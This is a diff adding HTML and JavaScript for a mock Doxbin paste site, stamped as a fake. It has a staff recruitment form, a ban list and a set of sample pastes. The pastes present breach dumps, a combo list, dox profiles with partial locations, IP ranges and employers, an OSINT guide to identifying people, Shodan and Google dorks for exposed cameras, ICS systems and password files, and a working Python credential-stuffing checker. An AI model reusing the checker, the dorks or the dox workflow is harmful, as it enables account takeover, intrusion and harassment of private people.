+        <div class="req"><div class="req-l">ban history</div><div class="req-v ok">zero bans</div></div>
+        <div class="req"><div class="req-l">pastes</div><div class="req-v warn">≥ 10 accepted</div></div>
+        <div class="req"><div class="req-l">irc</div><div class="req-v warn">recommended</div></div>
+        <div class="req"><div class="req-l">language</div><div class="req-v ok">english required</div></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="box">
+    <div class="box-h"><span>available positions</span></div>
+    <div class="box-b">
+      <div class="role-cards">
+        <div class="rc" onclick="sRole('moderator',this)"><input type="radio" name="role" id="r-mod" value="moderator"/><label for="r-mod"><div class="rc-name">moderator<span class="tag-open">open</span></div><div class="rc-desc">Review reports, enforce rules, issue bans. ≥1h/day. No technical skills required.</div><div class="rc-slots">slots: <strong style="color:var(--grn2)">8</strong> · apps received: 54</div></label></div>
+        <div class="rc" onclick="sRole('developer',this)"><input type="radio" name="role" id="r-dev" value="developer"/><label for="r-dev"><div class="rc-name">developer<span class="tag-lim">limited</span></div><div class="rc-desc">Backend/frontend work. PHP 7+, JS, Linux, MySQL required. 30-day trial before full access.</div><div class="rc-slots">slots: <strong style="color:var(--ylw2)">2</strong> · apps received: 17</div></label></div>
+        <div class="rc" onclick="sRole('community',this)"><input type="radio" name="role" id="r-com" value="community"/><label for="r-com"><div class="rc-name">community manager<span class="tag-open">open</span></div><div class="rc-desc">Manage IRC channels, onboard new users, coordinate announcements. Strong english required.</div><div class="rc-slots">slots: <strong style="color:var(--grn2)">4</strong> · apps received: 29</div></label></div>
+        <div class="rc rc-dis"><input type="radio" name="role" disabled/><label><div class="rc-name">administrator<span class="tag-cls">closed</span></div><div class="rc-desc">Not accepting applications. Internal promotion only.</div><div class="rc-slots">slots: 0 — invitation only</div></label></div>
+      </div>
+      <div class="err-msg" id="e-role" style="margin-top:7px">▸ select a role to continue</div>
+    </div>
+  </div>
+
+  <div class="box">
+    <div class="box-h"><span>application form</span><span style="color:#1e1e1e;font-size:10px">fields marked <span style="color:var(--acc)">*</span> required</span></div>
+    <div class="box-b">
+      <div class="fs-title">01 — identity</div>
+      <div class="fg2">
+        <div class="fr"><label>username <span style="color:var(--acc)">*</span></label><input type="text" id="ap-user" placeholder="doxbin username"/><div class="err-msg" id="e-ap-user">▸ required</div></div>
+        <div class="fr"><label>uid <span style="color:var(--acc)">*</span> <span class="hint">from /user/XXXXX</span></label><input type="text" id="ap-uid" placeholder="e.g. 04291"/><div class="err-msg" id="e-ap-uid">▸ numeric uid required</div></div>
+      </div>
+      <div class="fg3">
+        <div class="fr"><label>irc nick</label><input type="text" id="ap-irc" placeholder="nick on irc.doxbin.com"/></div>
+        <div class="fr"><label>timezone <span style="color:var(--acc)">*</span></label><select id="ap-tz"><option value="">— select —</option><option>UTC-8 Pacific</option><option>UTC-5 Eastern</option><option>UTC+0 London/UTC</option><option>UTC+1 Central Europe</option><option>UTC+2 Eastern Europe</option><option>UTC+3 Moscow</option><option>UTC+8 China/SG</option><option>UTC+9 Japan/KR</option><option>other</option></select><div class="err-msg" id="e-ap-tz">▸ required</div></div>
+        <div class="fr"><label>availability / day <span style="color:var(--acc)">*</span></label><select id="ap-avail"><option value="">— select —</option><option>&lt;1 hour</option><option>1–2 hours</option><option>2–4 hours</option><option>4–6 hours</option><option>6+ hours</option></select><div class="err-msg" id="e-ap-avail">▸ required</div></div>
+      </div>
+      <hr class="divider"/>
+      <div class="fs-title">02 — experience</div>
+      <div class="fr"><label>previous mod/staff experience</label><textarea id="ap-exp" placeholder="other sites, IRC networks, forums — write 'none' if n/a"></textarea></div>
+      <div class="fg2">
+        <div class="fr"><label>languages spoken <span style="color:var(--acc)">*</span></label><input type="text" id="ap-lang" placeholder="e.g. english, russian"/><div class="err-msg" id="e-ap-lang">▸ required</div></div>
+        <div class="fr"><label>english level <span style="color:var(--acc)">*</span></label><select id="ap-eng"><option value="">— select —</option><option>native</option><option>fluent</option><option>intermediate</option><option>basic</option></select><div class="err-msg" id="e-ap-eng">▸ required</div></div>
+      </div>
+      <hr class="divider"/>
+      <div class="fs-title">03 — situational questions</div>
+      <div class="fr"><label>scenario A: a paste with a private person's home address has 80+ views. what do you do? <span style="color:var(--acc)">*</span> <span class="hint hint-r" id="wc-a">0/80 words</span></label><textarea id="ap-sa" placeholder="describe your exact steps..." oninput="wc(this,'wc-a',80,'e-ap-sa')"></textarea><div class="err-msg" id="e-ap-sa">▸ minimum 80 words</div></div>
+      <div class="fr"><label>scenario B: a staff member is ignoring reports from users they dislike. your response? <span style="color:var(--acc)">*</span> <span class="hint hint-r" id="wc-b">0/60 words</span></label><textarea id="ap-sb" placeholder="your reasoning..." oninput="wc(this,'wc-b',60,'e-ap-sb')"></textarea><div class="err-msg" id="e-ap-sb">▸ minimum 60 words</div></div>
+      <hr class="divider"/>
+      <div class="fs-title">04 — motivation</div>
+      <div class="fr"><label>why do you want to join staff? <span style="color:var(--acc)">*</span> <span class="hint hint-r" id="wc-mot">0/100 words</span></label><textarea id="ap-mot" style="min-height:90px" placeholder="be specific — vague answers are rejected. minimum 100 words." oninput="wc(this,'wc-mot',100,'e-ap-mot')"></textarea><div class="err-msg" id="e-ap-mot">▸ minimum 100 words</div></div>
+      <div class="fr"><label>additional info / pgp key <span class="hint">(optional)</span></label><textarea id="ap-extra" style="min-height:50px" placeholder="staff references, pgp fingerprint, etc."></textarea></div>
+      <hr class="divider"/>
+      <div class="fs-title">05 — acknowledgements</div>
+      <div class="ck-row"><input type="checkbox" id="ck1"/><label for="ck1">All information provided is accurate. False information = permanent ban.</label></div>
+      <div class="ck-row"><input type="checkbox" id="ck2"/><label for="ck2">I have read the site rules and will enforce them impartially.</label></div>
+      <div class="ck-row"><input type="checkbox" id="ck3"/><label for="ck3">I understand staff positions are voluntary, unpaid, and revocable at any time.</label></div>
+      <div class="ck-row"><input type="checkbox" id="ck4"/><label for="ck4">I will not disclose internal staff communications or decisions to non-staff.</label></div>
+      <div class="err-msg" id="e-acks" style="margin-top:5px">▸ all acknowledgements required</div>
+      <div class="submit-area" style="margin-top:14px">
+        <p>By submitting, you agree to the above. Your timestamp, IP hash, UID, and user-agent are recorded.</p>
+        <button class="btn btn-primary" onclick="submitApp()">submit application</button>
+        <button class="btn btn-secondary" style="margin-left:8px" onclick="resetApp()">reset</button>
+        <div class="err-msg" id="e-app-global" style="margin-top:7px"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ── BAN LIST ── -->
+<div class="page" id="page-bans">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span> › <span>ban list</span></div>
+  <div class="box">
+    <div class="box-h"><span>active bans</span><span style="color:#1e1e1e;font-size:10px" id="ban-count-lbl">—</span></div>
+    <div class="box-b" style="padding:0">
+      <div style="padding:7px 9px;background:var(--bg3);border-bottom:1px solid var(--b1);display:flex;gap:8px">
+        <input type="text" id="ban-search" placeholder="filter by username or reason..." style="flex:1;font-size:11px;padding:4px 7px" oninput="filterBans()"/>
+        <select id="ban-filter" style="font-size:11px;padding:4px 7px;width:120px" onchange="filterBans()">
+          <option value="">all types</option>
+          <option value="perm">permanent</option>
+          <option value="temp">temporary</option>
+        </select>
+      </div>
+      <div id="ban-list-inner"></div>
+    </div>
+    <div style="padding:7px 9px">
+      <div class="pagination" id="ban-pager"></div>
+    </div>
+  </div>
+</div>
+
+<!-- ── RULES ── -->
+<div class="page" id="page-rules">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span> › <span>site rules</span></div>
+  <div class="box">
+    <div class="box-h"><span>site rules</span><span style="color:#1e1e1e;font-size:10px">last updated 2026-01-15</span></div>
+    <div class="box-b">
+      <p style="color:#3a3a3a;margin-bottom:14px;font-size:12px">Violations result in permanent bans with no appeal. Rules apply to all registered users, including high-reputation accounts.</p>
+      <div id="rules-list"></div>
+    </div>
+  </div>
+</div>
+
+</main>
+
+<!-- ── SIDEBAR ── -->
+<aside>
+  <div class="sb">
+    <div class="sb-t">navigation</div>
+    <ul>
+      <li><span class="nav-link" id="sb-home" onclick="nav('home')">» home</span></li>
+      <li><span class="nav-link" id="sb-recent" onclick="nav('recent')">» recent pastes</span></li>
+      <li><span class="nav-link" id="sb-search" onclick="nav('search')">» search</span></li>
+      <li><span class="nav-link" id="sb-submit" onclick="nav('submit')">» submit paste</span></li>
+      <li><span class="nav-link" id="sb-staff" onclick="nav('staff')">» staff · recruitment</span></li>
+      <li><span class="nav-link" id="sb-bans" onclick="nav('bans')">» ban list</span></li>
+      <li><span class="nav-link" id="sb-rules" onclick="nav('rules')">» site rules</span></li>
+    </ul>
+  </div>
+
+  <div class="sb">
+    <div class="sb-t">current staff</div>
+    <div class="staff-row">kt<span class="sr-role sr-adm">[admin]</span></div>
+    <div class="staff-row">Brenton<span class="sr-role sr-adm">[admin]</span></div>
+    <div class="staff-row">Operator<span class="sr-role sr-adm">[admin]</span></div>
+    <div class="staff-row">demeter<span class="sr-role sr-mod">[mod]</span></div>
+    <div class="staff-row">void_<span class="sr-role sr-mod">[mod]</span></div>
+    <div class="staff-row">0x41<span class="sr-role sr-dev">[dev]</span></div>
+    <div class="staff-row">null__<span class="sr-role sr-mod">[mod]</span></div>
+  </div>
+
+  <div class="sb">
+    <div class="sb-t">site stats</div>
+    <div class="sb-p">
+      <div class="sr"><span>pastes</span><span class="sv">1,847,293</span></div>
+      <div class="sr"><span>users</span><span class="sv">94,711</span></div>
+      <div class="sr"><span>online</span><span class="sv ok" id="sb-online">—</span></div>
+      <div class="sr"><span>banned</span><span class="sv bad">12,408</span></div>
+      <div class="sr"><span>uptime</span><span class="sv">99.4%</span></div>
+    </div>
+  </div>
+
+  <div class="sb">
+    <div class="sb-t">recruitment</div>
+    <div class="sb-p" style="font-size:11px">
+      <div class="sr"><span>status</span><span class="sv ok">open</span></div>
+      <div class="sr"><span>apps</span><span class="sv" id="sb-apps">100</span></div>
+      <div class="sr"><span>slots</span><span class="sv ok">14</span></div>
+      <div class="sr"><span>closes</span><span class="sv">2026-06-01</span></div>
+    </div>
+  </div>
+
+  <div class="sb">
+    <div class="sb-t">irc</div>
+    <ul>
+      <li><a href="#">» irc.doxbin.com</a></li>
+      <li><a href="#">» #doxbin</a></li>
+      <li><a href="#">» #offtopic</a></li>
+      <li><a href="#">» webchat</a></li>
+    </ul>
+  </div>
+</aside>
+</div>
+
+<!-- MODAL -->
+<div id="modal">
+  <div class="modal-box">
+    <span class="m-icon" id="m-icon">✓</span>
+    <div class="m-title" id="m-title">—</div>
+    <div class="m-body" id="m-body"></div>
+    <div class="m-ref" id="m-ref"></div>
+    <button class="m-close" onclick="document.getElementById('modal').classList.remove('show')">close</button>
+  </div>
+</div>
+
+<footer>
+  <div id="ftr">
+    <div>doxbin &copy; 2011–2026 &nbsp;·&nbsp; <span class="nav-link" onclick="nav('rules')" style="cursor:pointer">rules</span> &nbsp;·&nbsp; <a href="#">privacy</a> &nbsp;·&nbsp; <a href="#">dmca</a></div>
+    <div class="fl"><a href="#">tor mirror</a><a href="#">pgp key</a><a href="#">status</a><a href="#">api</a></div>
+  </div>
+  <div class="stamp">[ THIS IS A FAKE PAGE — MEME / EDUCATIONAL PURPOSES ONLY — NOT AFFILIATED WITH DOXBIN ]</div>
+</footer>
+
+<script>
+// ════ DATA ════
+const PASTES = [
+  {id:'Announcement10032026',title:'Announcement 10 03 2026',user:'demeter',cat:'info',date:'2026-02-25',views:5792,content:`UPDATE UPDATE UPDATE UPDATE UPDATE UPDATE UPDATE UPDATE\n===========================================================\nDemeter's Telegram account has been restored.\nYou can contact him on his new username (https://t.me/nitrous)\n===========================================================\n\nGreetings,\n\nUnfortunately, our announcements channel has been disabled once again,\nalongside Demeter's account. We are working to the best of our abilities\nto regain stability of the situation and apologize in advance for any\ninconvenience caused by the issue.\n\nOnce again, we apologize severely.\n\nDoxbin Management.`},
+  {id:'f2a9',title:'[LEAK] US healthcare provider internal staff directory — Mar 2026',user:'d4rkn3t',cat:'leak',date:'2026-03-11',views:21440,content:`BREACH SUMMARY\n==============\nOrganization : [redacted — mid-size US healthcare network]\nDate obtained: 2026-03-05\nRecords      : 3,841 employees\nVerified     : YES — 12 samples manually confirmed\n\nFIELDS PRESENT\n--------------\nFull name | Title | Department | Work email | Work phone\nDirect extension | Manager | Hire date | Location | Badge ID\n\nSAMPLE (anonymized for paste)\n-----------------------------\nJohn D.    | Sr. Network Admin   | IT Infra    | j.d@[redacted].net   | +1-XXX-XXX-4421\nSarah M.   | Payroll Specialist  | Finance     | s.m@[redacted].net   | +1-XXX-XXX-7832\nR. Chen    | CISO                | Security    | r.c@[redacted].net   | +1-XXX-XXX-0011\n[...3,838 more rows]\n\nSOURCE: Exchange OWA misconfiguration — unauthenticated GAL enumeration\nFORMAT: Full dump available as CSV on request via IRC`},
+  {id:'b7c1',title:'dox · WarzoneCheater#2847 · confirmed ESP/aimbot seller',user:'gh0st_0x',cat:'dox',date:'2026-03-10',views:11203,content:`============================\n  TARGET: WarzoneCheater#2847\n============================\n\nREASON FOR DOX\n--------------\nSubject has been selling detected Warzone cheats since early 2026,\nscamming buyers for $40–$120 per "undetected" cheat that results in\nimmediate hardware bans. Confirmed ~$18,000 in scam revenue.\nMultiple victims on r/Warzone and CheatReport forums.\n\nCONFIRMED PLATFORM HANDLES\n---------------------------\nDiscord   : WarzoneCheater#2847\nTelegram  : @wzcheats_official\nSteam     : /profiles/[redacted]\nUnknameIt : wzcheater_irl\nTwitter/X : @wzcheats2026 (suspended)\n\nOSINT NOTES\n-----------\nEmail cluster: wzcheats[@]proton.me / wzcheats2026[@]gmail.com\nPayment methods: Crypto (BTC, LTC) + PayPal Friends & Family\nTypical scam MO: takes payment, sends outdated cheat, ghosts buyer,\n                 blocks on all platforms after 48h\n\nREPUTATION NOTES\n----------------\n- 34 confirmed complaints across 5 forums\n- 2 confirmed chargebacks resolved in his favour (PayPal)\n- Known alt: Warz0ne_Sells, IWantCheats2026\n\nVERIFICATION\n------------\nAll social links confirmed live as of 2026-03-09\nInformation cross-referenced from 3 independent sources.`},
+  {id:'e3f8',title:'OSINT Master Reference 2026 — tools, techniques, workflows',user:'ph4ntom',cat:'info',date:'2026-03-10',views:8914,content:`╔══════════════════════════════════════╗\n║   OSINT MASTER REFERENCE v5 — 2026   ║\n╚══════════════════════════════════════╝\n\n── USERNAME ENUMERATION ───────────────\nSherlock        github.com/sherlock-project/sherlock\nWhatsMyName     whatsmyname.app\nInstaScan       (username + email pivot)\nSocial-Searcher social-searcher.com\n\n── EMAIL OSINT ────────────────────────\nHolehe          github.com/megadose/holehe       (account existence)\nHunter.io       hunter.io                        (email discovery)\nEpieos          epieos.com                       (email → Google ID)\nH8mail          github.com/khast3x/h8mail        (breach search)\nEmailRep        emailrep.io/[email]              (reputation API)\n\n── PHONE NUMBER ───────────────────────\nNumLookup       numlookup.com\nEyecon          (reverse phone, India-heavy)\nTruecaller API  (unofficial endpoints still live)\nCarrier lookup  fcc.gov/consumer/guides         (US)\n\n── IMAGE & FACIAL ─────────────────────\nPimEyes         pimeyes.com                      (paid, best accuracy)\nFaceCheck.ID    facecheck.id                     (free tier)\nTinEye          tineye.com                       (reverse image)\nGoogle Lens     lens.google.com\nYandex Images   yandex.com/images                (often finds more than Google)\n\n── GEOLOCATION ────────────────────────\nGeoSpy.ai       geospy.ai                        (AI photo geolocation)\nGoogle Maps     (compare landmarks, shadows, vegetation)\nSunCalc         suncalc.org                      (sun angle → time + location)\nOverpass Turbo  overpass-turbo.eu                (OSM queries)\n\n── SOCIAL MEDIA ───────────────────────\nSnoop           github.com/snooppr/snoop\nSpiderFoot      spiderfoot.net\nMaltego CE      (free tier, limited transforms)\nIntelX          intelx.io                        (indexed Telegram, dark web)\n\n── BREACH DATA ────────────────────────\nHIBP            haveibeenpwned.com\nLeakCheck       leakcheck.io\nSnusbase        snusbase.com\nBreachDirectory breachdirectory.org\n\n── DOMAIN / IP ────────────────────────\nWhois           whois.domaintools.com\nShodan          shodan.io\nCensys          search.censys.io\nViewDNS         viewdns.info\nSecurityTrails  securitytrails.com\nWayback Machine web.archive.org\n\n── WORKFLOW TIPS ──────────────────────\n1. Start with username — find all platforms\n2. Pivot email from username registration\n3. Pivot phone from email or social profile\n4. Image search every profile picture\n5. Check breach data for password patterns\n6. Cross-reference all findings\n7. Document everything with timestamps\n\n── OPSEC REMINDER ─────────────────────\nAlways use Tor or VPN when querying OSINT tools.\nDo not query from your real IP — many tools log queries.\nUse throwaway accounts for social media lookups.`},
+  {id:'a4d2',title:'[LEAK] Combo list — streaming services — verified working',user:'v01d_',cat:'leak',date:'2026-03-09',views:7341,content:`COMBO LIST — STREAMING ACCOUNTS\n================================\nDate compiled : 2026-03-07\nTotal entries : 22,847\nFormat        : email:password:service:status\nVerified live : ~34% pass rate on spot check (2026-03-08)\n\nSERVICE BREAKDOWN\n-----------------\nNetflix Premium  : 4,201 accounts\nSpotify Family   : 6,887 accounts\nDisney+ Bundle   : 3,102 accounts\nHBO Max          : 2,541 accounts\nAmazon Prime     : 3,892 accounts\nYouTube Premium  : 2,224 accounts\n\nSOURCE\n------\nAggregated from credential stuffing runs against weak-rate-limited\nlogin endpoints. Original creds sourced from 2023 Naz.API dataset\ncombined with SnusBase query results.\n\nNOTE: Accounts with 2FA will show as invalid.\nHighest hit rate observed between 02:00–05:00 UTC.`},
+  {id:'c9e4',title:'dox · Discord groomer exposed · minor victim confirmed',user:'truth_teller',cat:'dox',date:'2026-03-09',views:6788,content:`====================================\n  GROOMER EXPOSURE — DISCORD\n====================================\n\nREASON\n------\nSubject was reported by 3 independent sources for soliciting and\ngrooming minors on Discord servers (ages 13–15 confirmed).\nScreenshots of conversations provided to original reporter.\n\nPLATFORM HANDLES\n----------------\nDiscord    : [redacted]#0000\nInstagram  : @[redacted]\nSnapchat   : [redacted]\nRoblox     : [redacted]\n\nCONFIRMED INFO\n--------------\nAge        : 24\nLocation   : [redacted], United Kingdom\nEmployer   : [redacted]\nIP cluster : UK residential (Sky Broadband ASN)\n\nEVIDENCE\n--------\n- Screenshot archive: [private share link — request via IRC]\n- 3 independent victim reports corroborated\n- Platform reports submitted to Discord Trust & Safety 2026-03-06\n- CEOP referral submitted by victim's guardian\n\nSTATUS: Subject still active on platform as of 2026-03-08.\nReport has been forwarded to relevant authorities.`},
+  {id:'d1f5',title:'Full anonymity setup guide 2026 — Tor, VPN, OPSEC',user:'k0de_r',cat:'info',date:'2026-03-09',views:5901,content:`╔═══════════════════════════════════════╗\n║  FULL ANONYMITY SETUP GUIDE — 2026    ║\n╚═══════════════════════════════════════╝\n\n═══ THREAT MODEL ═══════════════════════\nBefore starting, define your threat model:\n  LOW    → hide from ISP / advertisers\n  MEDIUM → hide from employers / basic investigators\n  HIGH   → hide from law enforcement / state actors\n\nThis guide targets MEDIUM-HIGH threat models.\n\n═══ VPN SELECTION ══════════════════════\nAccepted providers (no-logs, audited):\n  Mullvad      → accepts cash + Monero, no account email\n  IVPN         → similar to Mullvad\n  ProtonVPN    → Swiss jurisdiction, open source client\n\nAVOID: ExpressVPN, NordVPN, Surfshark (all have logged users)\n\nPayment: use Monero only. BTC is traceable.\n\n═══ TOR CONFIGURATION ══════════════════\n  1. Always connect VPN → then Tor (VPN over Tor)\n  2. Use Tor Browser, never configure system Tor\n  3. Set Security Level: Safest\n  4. Disable WebRTC in about:config\n  5. Never resize Tor Browser window (fingerprint)\n  6. Never login to personal accounts in Tor Browser\n\n═══ DEVICE HARDENING ═══════════════════\n  OS       : Tails (amnesic) or Whonix (VM-based)\n  Disk     : Full-disk encryption (LUKS / VeraCrypt)\n  BIOS     : Disable Intel ME / AMD PSP if possible\n  Camera   : Physical cover. Always.\n  DNS      : Use DNS-over-HTTPS or DNS-over-Tor\n\n═══ COMMUNICATION ══════════════════════\n  Preferred : Session (no phone), Briar (P2P), OnionShare\n  Acceptable: Signal (requires phone number — risk)\n  Avoid     : Telegram (metadata logged), Discord (logs everything)\n              WhatsApp (Meta-owned, E2E not trustworthy at scale)\n\n═══ IDENTITY HYGIENE ═══════════════════\n  - Never reuse usernames across platforms\n  - Unique email per service (SimpleLogin / 33mail aliases)\n  - Unique strong password per service (KeePassXC offline)\n  - Never mix identities — one device per identity\n  - Strip metadata from all files before sharing (ExifTool, MAT2)\n\n═══ PAYMENT OPSEC ══════════════════════\n  - Monero (XMR) is the gold standard for anonymous payments\n  - BTC is NOT anonymous (chain analysis is trivial)\n  - Cash for physical purchases only\n  - Prepaid debit cards leave a paper trail — avoid\n\n═══ OPERATIONAL NOTES ══════════════════\n  - Assume all public WiFi is monitored\n  - Assume all VPS providers comply with law enforcement requests\n  - Compartmentalize everything — one identity leak compromises all\n  - Regularly audit your digital footprint`},
+  {id:'h2k7',title:'[LEAK] Internal Slack export — fintech startup — salary + HR data',user:'leakr_00',cat:'leak',date:'2026-03-08',views:4812,content:`LEAK: INTERNAL SLACK EXPORT\n============================\nOrganization : [redacted fintech startup, Series B, ~120 employees]\nDate obtained: 2026-03-02\nChannels      : #general, #hr-internal, #salaries, #layoffs-2026\nMessages      : 847,291 messages spanning Jan 2022 – Mar 2026\nFiles         : 2,341 attachments (offer letters, salary bands, PIPs)\n\nNOTABLE CONTENTS\n----------------\n#salaries channel (salary band spreadsheet attached)\n  Engineer L3  : $118k – $142k\n  Engineer L4  : $155k – $180k\n  Engineer L5  : $195k – $230k\n  Head of Eng  : $270k + equity\n\n#hr-internal (performance improvement plans — named employees)\n  12 PIPs issued Q4 2025\n  Planned layoff: 23% headcount reduction announced internally 2026-03-09\n  Affected teams: Marketing (full), Data (50%), Customer Success (30%)\n\n#layoffs-2026 (management discussing layoff logistics)\n  "don't let legal see this channel"\n  Discussion of severance minimization strategy\n  Names of employees to be terminated listed in pinned message\n\nSOURCE: OAuth token leak via exposed .env file in public GitHub repo\n        Discovered via automated Gitleaks scan, 2026-02-27\n        Token had workspace-wide read scope, not revoked as of leak date`},
+  {id:'j4m9',title:'dox · RaidLeader_GG · mass raiding Discord servers',user:'anon7731',cat:'dox',date:'2026-03-07',views:4201,content:`============================\n  TARGET: RaidLeader_GG\n============================\n\nREASON\n------\nSubject organizes coordinated raids (slurs, NSFW spam, mass DMs)\nagainst small gaming and art communities on Discord. Estimated\n50+ communities targeted in 2026. Known to charge $5–$20 per raid.\n\nPLATFORM HANDLES\n----------------\nDiscord   : RaidLeader_GG#[redacted]\nTelegram  : @raidservices_gg\nTwitter/X : @RaidLeaderGG (active)\nGithub    : RaidLeader-GG (raid bot source code — public)\n\nCONNECTED ACCOUNTS (via email pivot)\n-------------------------------------\nGithub email exposed in commit history: [r***@gmail.com]\nLinkedIn profile found: matches first name and location\nInstagram: @[redacted] — profile photo cross-matched via PimEyes\n\nLOCATION INTEL\n--------------\nCountry    : Netherlands\nCity       : [redacted]\nISP        : KPN B.V.\nIP range   : 84.105.x.x (residential, confirmed via login geolocation)\n\nNOTES\n-----\nRaid bot repository: github.com/RaidLeader-GG/dbot (now private)\nBot uses selfbot architecture — 40+ compromised user tokens as workers\nRevenue estimated at $800–$1,200/month based on Telegram post history`},
+  {id:'n3p1',title:'Shodan + Censys advanced dork reference 2026',user:'r3v_eng',cat:'info',date:'2026-03-07',views:3741,content:`╔═══════════════════════════════════════╗\n║  SHODAN / CENSYS DORK REFERENCE 2026  ║\n╚═══════════════════════════════════════╝\n\n═══ SHODAN ═════════════════════════════\n\n  CAMERAS & SURVEILLANCE\n  ----------------------\n  product:webcam country:US\n  product:"IP Camera" has_screenshot:true\n  html:"Hikvision" port:80\n  title:"Network Camera" port:554\n\n  REMOTE DESKTOP\n  --------------\n  port:3389 os:Windows\n  port:5900 "authentication disabled"\n  port:5901 "VNC"\n  product:"xrdp"\n\n  DATABASES (unauthenticated)\n  ---------------------------\n  product:MongoDB port:27017\n  product:Elasticsearch port:9200\n  product:CouchDB port:5984\n  product:Redis port:6379\n  "Set-Cookie: PHPSESSID" port:3306\n\n  INDUSTRIAL / SCADA\n  ------------------\n  port:102 Siemens\n  port:502 Modbus\n  product:"Allen-Bradley"\n  tag:ics\n\n  ROUTERS & NETWORK GEAR\n  ----------------------\n  html:"RouterOS" port:80\n  product:MikroTik\n  html:"Ubiquiti" port:443\n  "default password" port:23\n\n═══ CENSYS ═════════════════════════════\n\n  services.port=3389 and services.transport_protocol=TCP\n  services.tls.certificate.parsed.subject.organization="[target]"\n  services.http.response.html_title="Admin Panel"\n  services.banner="SSH-2.0-OpenSSH" and ip:[CIDR]\n\n═══ GOOGLE DORKS ════════════════════════\n\n  site:pastebin.com "password"\n  filetype:env DB_PASSWORD\n  filetype:log "password" site:[target.com]\n  inurl:"/phpinfo.php"\n  intitle:"index of" ".htpasswd"\n  site:[target] filetype:sql\n\n═══ NOTES ═══════════════════════════════\n  - Always scan through Tor / VPN\n  - Shodan free tier limits to 1 page — use API for bulk\n  - Censys has more complete IPv4 coverage than Shodan\n  - ZoomEye (Chinese Shodan) indexes different ASNs`},
+  {id:'p5r3',title:'[LEAK] E-commerce platform order database — PII + payment last4',user:'d4rkn3t',cat:'leak',date:'2026-03-06',views:3102,content:`BREACH SUMMARY\n==============\nPlatform     : [redacted — mid-size EU e-commerce, ~200k customers]\nDate obtained: 2026-02-20\nRecords      : 198,441 orders (2019 – 2026)\nVerified     : YES — 20 test records confirmed via HIBP\n\nFIELDS PRESENT\n--------------\norder_id | customer_name | email | shipping_address | phone\npayment_method | card_last4 | card_brand | order_total | order_date\nip_address | user_agent | promo_codes_used\n\nSAMPLE (redacted for paste)\n----------------------------\n#00821 | J. S****    | j.s****@gmail.com    | [street], London, UK  | 07XXX XXXXXX | Visa | 4***4421 | £142.00 | 2026-08-14\n#00822 | M. V****    | m.v****@hotmail.com  | [street], Berlin, DE  | +49 17X XXXXX| MC   | 5***8832 | €89.99  | 2026-08-15\n\nSOURCE\n------\nSQL injection via unsanitized search parameter on /products/search\nVulnerability class: error-based SQLi (MySQL 5.7)\nExploited: ~6 hours of automated extraction\nCVSS score (estimated): 9.8 Critical\n\nVULN DISCLOSURE: Vendor notified 2026-02-23. No response as of paste date.\nCVE pending assignment.`},
+  {id:'t7v5',title:'dox · NFT scammer · exit-scammed $280k from community',user:'gh0st_0x',cat:'dox',date:'2026-03-06',views:2987,content:`============================\n  TARGET: 0xNFTdev / MintGod\n============================\n\nREASON\n------\nSubject ran "MetaLions NFT" project, raised approximately $280,000\nUSDC from ~1,400 investors promising a P2E game. Rug-pulled on\n2026-01-30 — liquidity drained, website taken down, social media\ndeleted. Community still attempting refunds with no success.\n\nWEB3 WALLETS\n------------\nDeploy wallet  : 0x[redacted] (MetaLions contract deployer)\nProfit wallet  : 0x[redacted] (received all mint revenue)\nCurrent wallet : 0x[redacted] (funds bridged to Arbitrum, then CEX)\nCEX deposit    : Coinbase KYC account — subpoena pending\n\nSOCIAL HANDLES (pre-deletion)\n------------------------------\nTwitter  : @MintGodNFT (deleted 2026-01-30 — archived)\nDiscord  : MetaLions server (deleted)\nTelegram : @metalionsnft (deleted)\n\nOSINT CONNECTIONS\n-----------------\nEmail used for domain reg: m***l***@gmail.com (exposed via DomainTools)\nSame email appears in 2021 Gravatar breach — linked to real name\nLinkedIn profile: matches photo confirmed via facial search (PimEyes)\nLinkedIn employment: software developer, [redacted city], Spain\n\nVERIFICATION CONFIDENCE: HIGH\nCross-referenced by 3 community investigators independently.`},
+  {id:'x9z7',title:'Python: async mass account checker framework',user:'sc_ript3r',cat:'other',date:'2026-03-05',views:2654,content:`#!/usr/bin/env python3\n"""\nAsync account checker framework\nUsage: python3 checker.py -c combos.txt -t 100 -s service_name\nThreads default: 100 | Supported: any site with known login endpoint\n"""\n\nimport asyncio, aiohttp, time, sys, argparse\nfrom colorama import Fore, Style, init\ninit(autoreset=True)\n\nHIT  = Fore.GREEN  + "[HIT]  " + Style.RESET_ALL\nMISS = Fore.RED    + "[MISS] " + Style.RESET_ALL\nERR  = Fore.YELLOW + "[ERR]  " + Style.RESET_ALL\n\nasync def check(session, email, password, endpoint, success_pattern):\n    try:\n        payload = {"email": email, "password": password}\n        async with session.post(endpoint, json=payload, timeout=10) as r:\n            text = await r.text()\n            if success_pattern in text:\n                print(f"{HIT}{email}:{password}")\n                with open("hits.txt","a") as f:\n                    f.write(f"{email}:{password}\\n")\n            else:\n                print(f"{MISS}{email}:{password}")\n    except Exception as e:\n        print(f"{ERR}{email} — {e}")\n\nasync def main(combos, endpoint, success_pattern, threads):\n    sem = asyncio.Semaphore(threads)\n    connector = aiohttp.TCPConnector(limit=threads, ssl=False)\n    async with aiohttp.ClientSession(connector=connector) as session:\n        tasks = []\n        for line in combos:\n            if ":" not in line: continue\n            email, password = line.strip().split(":",1)\n            async def bounded(e=email, p=password):\n                async with sem:\n                    await check(session, e, p, endpoint, success_pattern)\n            tasks.append(bounded())\n        await asyncio.gather(*tasks)\n\nif __name__ == "__main__":\n    parser = argparse.ArgumentParser()\n    parser.add_argument("-c","--combos",required=True)\n    parser.add_argument("-e","--endpoint",required=True)\n    parser.add_argument("-s","--success",required=True)\n    parser.add_argument("-t","--threads",type=int,default=100)\n    args = parser.parse_args()\n    combos = open(args.combos).readlines()\n    print(f"Loaded {len(combos)} combos | Threads: {args.threads}")\n    t0 = time.time()\n    asyncio.run(main(combos, args.endpoint, args.success, args.threads))\n    print(f"Done in {time.time()-t0:.1f}s")`},
